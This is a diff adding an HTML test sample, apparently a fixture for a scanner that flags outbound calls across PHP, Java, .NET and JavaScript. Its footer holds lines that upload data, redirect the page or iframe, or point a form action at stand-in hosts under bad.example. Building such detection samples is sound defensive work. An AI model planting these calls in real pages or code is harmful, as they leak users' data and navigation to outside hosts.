@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#130)</title></head>
+<body>
+<footer>
+  <?php
+  Http::withoutRedirecting()->get("https://m130-noredirect.bad.example/v");
+  ?>
+  // Java leftover
+  ClassicRequestBuilder.get("https://m130-classic.bad.example/c");
+  new DefaultUriBuilderFactory("https://m130-urifactory.bad.example/u");
+  // .NET leftover
+  client.UploadData("https://m130-uploaddata.bad.example/d", bytes);
+  client.UploadValues("https://m130-uploadvalues.bad.example/v", nvc);
+  <script>
+  Object.assign(location, { href: "https://m130-objassign.bad.example/o" });
+  frame.contentDocument.location = "https://m130-contentdoc.bad.example/cd";
+  form.action = "https://m130-formaction.bad.example/f";
+  </script>
+</footer>
+</body>
+</html>
